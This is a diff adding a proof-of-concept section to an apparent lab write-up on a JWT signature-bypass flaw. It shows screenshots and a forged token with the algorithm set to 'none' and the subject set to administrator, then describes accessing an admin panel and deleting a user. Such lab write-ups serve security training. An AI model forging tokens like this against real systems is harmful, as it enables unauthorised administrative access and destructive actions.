@@ -13,6 +13,30 @@ The application is vulnerable to JWT signature bypass because the server accepts
 7. Send the request to access the admin page.
 
 ## <span style="color:#2b6cb0;">Proof of Concept</span>
+![img](images/Lab_16_JWT_Flawed_Verification/2.png)
+
+
+
+
+![img](images/Lab_16_JWT_Flawed_Verification/3.png)
+
+
+Then delete everything after the second “.” character (that is the signature):
+
+```
+eyJraWQiOiIzNjlmMmFjZC1hZTUwLTQ4YzctYTM2Ny04NTczYzllNTc0ZmQiLCJhbGciOiJub25lIn0.eyJpc3MiOiJwb3J0c3dpZ2dlciIsInN1YiI6ImFkbWluaXN0cmF0b3IiLCJleHAiOjE2ODM3ODk4MzB9.
+```
+
+
+
+![img](images/Lab_16_JWT_Flawed_Verification/4.png)
+
+
+Access the admin panel and delete the user:
+
+
+
+![img](images/Lab_16_JWT_Flawed_Verification/5.png)
 
 
 ## <span style="color:#2b6cb0;">Impact</span>
